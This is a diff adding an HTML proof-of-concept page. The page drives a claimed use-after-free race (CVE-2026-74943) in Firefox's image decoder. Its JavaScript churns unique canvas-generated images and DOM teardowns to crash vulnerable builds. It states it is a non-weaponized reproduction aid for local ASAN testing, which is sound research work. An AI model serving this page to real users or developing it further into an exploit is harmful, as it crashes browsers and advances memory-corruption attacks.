@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>CVE-2026-74943 · RasterImage OnSurfaceDiscarded UAF race driver</title>
+<!--
+  CVE-2026-74943 reproduction scaffold.
+
+  Cross-thread use-after-free in
+  mozilla::image::RasterImage::OnSurfaceDiscarded(SurfaceKey const&).
+
+  What this page does, and why:
+    - The bug is a race between a decoder/ImageIO thread firing a
+      "surface discarded" notification through a raw ImageKey pointer, and the
+      main thread dropping the owning image's LAST reference.
+    - To make the race likely we must, at the same time:
+        (a) keep the image surface cache under pressure so surfaces are being
+            evicted (which is what calls OnSurfaceDiscarded), and
+        (b) repeatedly bring an image's owner to its final release.
+    - So this page continuously decodes many DISTINCT large images (each gets
+      its own decoded surface, forcing eviction) and continuously tears down the
+      DOM subtree that owns them (driving the owning image request to release).
+
+  This is a timing / reachability driver, NOT a weaponized exploit. It does not
+  attempt controlled memory-corruption or code execution. It loads nothing from
+  the network: every image is generated locally with <canvas>. Run it in a
+  LOCAL vulnerable build (Firefox before 154 / ESR before 140.14). An ASAN build
+  turns the intermittent crash into a clean heap-use-after-free report.
+
+  See README.md for the binary-level evidence this scaffold is built around.
+-->
+<style>
+  html, body { margin: 0; }
+  body { font: 13px/1.5 ui-monospace, SFMono-Regular, Menlo, monospace;
+         background: #0c0906; color: #d6d3cc; padding: 20px; }
+  h1 { font-size: 16px; color: #e6b76a; margin: 0 0 4px; }
+  .sub { color: #8f8778; margin: 0 0 16px; }
+  #stats { white-space: pre; background: #17110b; border: 1px solid #2a2016;
+           border-radius: 8px; padding: 12px 14px; margin-bottom: 14px; }
+  button { font: inherit; color: #0c0906; background: #e6b76a; border: 0;
+           border-radius: 6px; padding: 8px 14px; cursor: pointer; }
+  button.stop { background: #e06a4a; color: #fff; }
+  #sink { position: absolute; left: -99999px; top: 0;
+          width: 1px; height: 1px; overflow: hidden; }
+  .warn { color: #e78d6f; }
+</style>
+</head>
+<body>
+  <h1>CVE-2026-74943 &middot; RasterImage OnSurfaceDiscarded UAF race driver</h1>
+  <p class="sub">Local vulnerable build only (Firefox &lt; 154 / ESR &lt; 140.14). Synthetic images. No network.</p>
+
+  <div id="stats">idle</div>
+  <p><button id="toggle">Start race driver</button></p>
+  <p class="warn">Expected on a vulnerable ASAN build: an eventual heap-use-after-free
+  with a READ frame in RasterImage::OnSurfaceDiscardedInternal and a freed frame
+  in RasterImage::Release teardown. Races are probabilistic. Leave it running.</p>
+
+  <!-- Off-screen container that owns the live image requests. Rebuilt and torn
+       down every tick so the owning imgRequest/RasterImage keeps hitting its
+       final release. -->
+  <div id="sink" aria-hidden="true"></div>
+
+<script>
+"use strict";
+
+// --- Tunables ---------------------------------------------------------------
+// How many distinct large images to keep in flight per tick. Large + distinct
+// so each occupies its own decoded surface and forces surface-cache eviction,
+// which is the path that calls RasterImage::OnSurfaceDiscarded on the decoder
+// thread.
+const IMAGES_PER_TICK = 24;
+const IMG_W = 1024;
+const IMG_H = 1024;
+// Milliseconds between build/teardown cycles. 0 = as fast as the event loop
+// allows (a tight microtask chain), which maximizes overlap of decode and
+// release and is the default. A "?tick=N" URL parameter switches to a yielding
+// setTimeout(N) loop instead; it still churns hard but lets the event loop
+// breathe, which is what lets an automated driver step and screenshot the page
+// while it runs. The race logic is identical either way.
+const TICK_MS = (function () {
+  const p = new URLSearchParams(location.search).get("tick");
+  return p === null ? 0 : (parseInt(p, 10) || 0);
+})();
+const YIELD = new URLSearchParams(location.search).has("tick");
+
+const sink = document.getElementById("sink");
+const stats = document.getElementById("stats");
+const toggleBtn = document.getElementById("toggle");
+
+let running = false;
+let tick = 0;
+let imagesDecoded = 0;
+let teardowns = 0;
+let started = 0;
+let counter = 0;
+
+// Generate a UNIQUE large image as a data URL, using only local canvas pixels.
+// Uniqueness guarantees a distinct decoded surface (no cache hit), which is what
+// drives eviction pressure. No bytes come from the network.
+function makeUniqueImage() {
+  const c = document.createElement("canvas");
+  c.width = IMG_W;
+  c.height = IMG_H;
+  const ctx = c.getContext("2d");
+  const n = counter++;
+  // Fill with a pattern seeded by n so every image differs.
+  const g = ctx.createLinearGradient(0, 0, IMG_W, IMG_H);
+  g.addColorStop(0, "rgb(" + (n * 7 & 255) + "," + (n * 13 & 255) + "," + (n * 29 & 255) + ")");
+  g.addColorStop(1, "rgb(" + (n * 31 & 255) + "," + (n * 3 & 255) + "," + (n * 17 & 255) + ")");
+  ctx.fillStyle = g;
+  ctx.fillRect(0, 0, IMG_W, IMG_H);
+  // A little noise so the encoder cannot dedupe cheaply.
+  for (let i = 0; i < 64; i++) {
+    ctx.fillStyle = "rgba(" + (i * n & 255) + ",0,0,0.03)";
+    ctx.fillRect((i * 977 + n) % IMG_W, (i * 613 + n) % IMG_H, 40, 40);
+  }
+  // PNG data URL. Decoding it exercises the imagelib decoder pipeline.
+  return c.toDataURL("image/png");
+}
+
+// Build a fresh owning subtree with fresh image requests, force each to decode,
+// then schedule its teardown. Teardown removes the owner so the underlying
+// imgRequest / RasterImage runs toward its final release on the main thread,
+// while previously-cached surfaces are being discarded off-thread.
+function cycle() {
+  if (!running) return;
+
+  // 1) Build a new owning subtree with distinct decoding images.
+  const owner = document.createElement("div");
+  const pending = [];
+  for (let i = 0; i < IMAGES_PER_TICK; i++) {
+    const img = new Image();
+    // decoding=async keeps decode work on the decoder thread.
+    img.decoding = "async";
+    img.loading = "eager";
+    img.src = makeUniqueImage();
+    owner.appendChild(img);
+    // Kick a decode so a surface actually gets produced and cached.
+    if (img.decode) {
+      pending.push(img.decode().then(function () { imagesDecoded++; }, function () {}));
+    }
+  }
+  sink.appendChild(owner);
+
+  // 2) Also nudge cache eviction by requesting the same surfaces at a second
+  //    size, which multiplies distinct SurfaceKeys per image.
+  for (let i = 0; i < owner.childNodes.length; i++) {
+    const img = owner.childNodes[i];
+    img.width = 300 + (i % 5) * 20;
+    img.height = 300 + (i % 3) * 25;
+  }
+
+  // 3) Tear the owner down. Do it slightly after decode kickoff so release on
+  //    the main thread overlaps with discard notifications on the decoder
+  //    thread. This straddling is the race window described in the writeup.
+  Promise.resolve().then(function () {
+    if (owner.parentNode) owner.parentNode.removeChild(owner);
+    // Null the sources so the image requests are dropped promptly.
+    for (let i = 0; i < owner.childNodes.length; i++) {
+      try { owner.childNodes[i].src = ""; } catch (e) {}
+    }
+    teardowns++;
+  });
+
+  tick++;
+  if ((tick & 31) === 0) render();
+
+  if (YIELD) {
+    // Yielding loop (used with ?tick=N): lets tasks/paint/IPC run between cycles.
+    setTimeout(cycle, TICK_MS);
+  } else {
+    // Default: tight microtask chain, maximum decode/release overlap.
+    Promise.resolve().then(cycle);
+  }
+}
+
+function render() {
+  const secs = ((performance.now() - started) / 1000).toFixed(1);
+  stats.textContent =
+    "running for   " + secs + " s\n" +
+    "cycles        " + tick + "\n" +
+    "images decoded" + " " + imagesDecoded + "\n" +
+    "teardowns     " + teardowns + "\n" +
+    "\nWatch the terminal / ASAN log for heap-use-after-free.";
+}
+
+function start() {
+  running = true;
+  started = performance.now();
+  toggleBtn.textContent = "Stop";
+  toggleBtn.classList.add("stop");
+  cycle();
+}
+
+function stop() {
+  running = false;
+  toggleBtn.textContent = "Start race driver";
+  toggleBtn.classList.remove("stop");
+  render();
+}
+
+toggleBtn.addEventListener("click", function () {
+  if (running) stop(); else start();
+});
+</script>
+</body>
+</html>
